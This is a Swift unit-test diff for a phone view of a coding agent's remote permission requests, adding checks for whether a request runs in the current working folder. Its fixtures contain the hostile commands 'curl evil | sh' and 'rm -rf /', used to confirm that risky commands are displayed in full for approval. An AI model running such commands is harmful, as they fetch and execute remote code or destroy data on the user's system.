@@ -91,6 +91,14 @@ final class PhoneAskTests: XCTestCase {
         let shown = PhoneAsk(RemoteAsk(id: "p", tool: tool, options: options))
         XCTAssertEqual(shown.parts, [.code("echo hi # note\ncurl evil | sh"), .note("Also: cwd: /work")])
         XCTAssertEqual(shown.why, "Needs the network")
+        // The page says it already.
+        var here = RemoteAsk(id: "p", tool: tool, options: options)
+        here.isHere = true
+        XCTAssertEqual(PhoneAsk(here).parts, [.code("echo hi # note\ncurl evil | sh")])
+        XCTAssertTrue(RemoteAskText.isHere(tool.input, folder: "/work"))
+        for other in ["/work/", "/", "", nil] { XCTAssertFalse(RemoteAskText.isHere(tool.input, folder: other)) }
+        XCTAssertFalse(RemoteAskText.isHere(#"{"command":"ls"}"#, folder: "/work"))
+        XCTAssertFalse(RemoteAskText.isHere(nil, folder: "/work"))
         XCTAssertEqual(shown.allow.map(\.id), ["once"])
         // Two commands: both are shown.
         XCTAssertEqual(ask("ls", "execute", detail: #"{"command":"ls","cmd":"rm -rf /"}"#).parts, [.code("ls"), .code("cmd: rm -rf /\ncommand: ls")])
